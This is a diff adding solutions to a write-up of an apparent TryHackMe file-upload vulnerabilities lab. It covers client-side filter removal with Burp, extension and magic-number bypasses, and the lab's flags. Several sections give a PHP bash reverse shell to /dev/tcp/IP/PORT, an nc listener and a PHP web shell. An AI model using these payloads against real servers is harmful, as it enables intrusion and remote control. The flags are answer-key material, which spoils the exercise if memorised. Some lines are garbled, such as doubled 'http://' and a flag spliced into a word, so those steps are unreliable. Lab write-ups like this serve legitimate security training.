@@ -27,3 +27,48 @@ Upload a new file named `mountains.jpg` to get the flag.
 
 ## Get either a web shell or a reverse shell on the machine.
 What's the flag in the /var/www/ directory of the server?
+Upload `<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'");` as a php-file. Start a listener using `nc -lnvp PORT` and execute the script by accessing `http://shell.uploadvulns.thm/resources/shell.php`. After the reverse shell is opened you can get the flag by using `cat /var/www/flag.txt`.
+
+**THM{YWFhY2U3ZGI4N2QxNmQzZjk0YjgzZDZk}**
+
+_Note you can also use a webshell using `<?php system($_GET['cmd']); ?>` and getting the flag using `http://shell.uploadvulns.thm/resources/shell.php?cmd=cat /var/www/flag.txt;`. But I prefer reverse shells (assuming that my actions are legal)._
+
+# Filtering
+## What is the traditionally predominant server-side scripting language?
+**php**
+
+## When validating by file extension, what would you call a list of accepted extensions (whereby the server rejects any extension not in the list)?
+**whitelist**
+
+## [Research] What MIME type would you expect to see when uploading a CSV file?
+**text/csv**
+
+# Bypassing Client-Side Filtering
+## What is the flag in /var/www/?
+Use gobuster to find out the directory where uploaded images are stored (/images). Open Burpsuite and change the interception-options to intercept js-files as well. Visit `java.uploadvulns.thm` and intercept the request.
+
+_Note: Eventually you have to reconfigure the target details, otherwise Burpsuite may try to intercept the site as https instead of http._
+
+When intercepting the request make sure to instruct Burpsuite to also intecept the responses. When you go through the interceptions you can remove the "client-side-filter"-script and the "firstload"-script
+and drop the interceptions when they are send to your device, deactivate the interception. Create a reverse-shell using `<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'");` and open a listener using `nc -lnvp PORT`. Upload the php-file and access it via `java.uploadvulns.thm/images/shell.php` and a remote-shell will open. Once the shell is established use `cat /var/www/flag.txt` to access the flag.
+
+**THM{NDllZDQxNjJjOTE0YWNhZGY3YjljNmE2}**
+
+# Bypassing Server-Side Filtering: File Extensions
+## What is the flag in /var/www/?
+Use gobuster to enumerate the directories of the site. Go to `http://http://annex.uploadvulns.thm/`. Create a remote-shell using `<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'");` and save it as a .php5-file. Type in `select` to select the .php5-file and upload it using `upload`. After that move to `http://http://annex.uploadvulns.thm/privacy`. Start a listener using `nc -lnvp PORT` and select the uploaded file to start the reverse-shell. Once the shell is established use `cat /var/www/flag.txt` to get the flag.
+
+**THM{MGEyYzJiYmI3ODIyM2FlNTNkNjZjYjFl}**
+
+# Bypassing Server-Side Filtering: Magic Numbers
+## Grab the flag from /var/www/
+Create a php-remote-shell using `AAAAAA <?php exec("/bin/bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'");`. Open a hexeditor and change the first 12 values from "41 41 41 41  41 41" to "47 49 46 38 37 61". Upload the file, start a listener using `nc -lnvp PORT` and access the file by accessing `http://magic.uploadvulns.thm/graphics/shell.php`. In the shell uTHM{MWY5ZGU4NzE0ZDlhNjE1NGM4ZThjZDJh}se `cat /var/www/flag.txt` to get the flag.
+
+**THM{MWY5ZGU4NzE0ZDlhNjE1NGM4ZThjZDJh}**
+
+# Example Methodology
+## Read the example methodology
+**No answer needed**
+
+# Challenge
+## Hack the machine and grab the flag from /var/www/
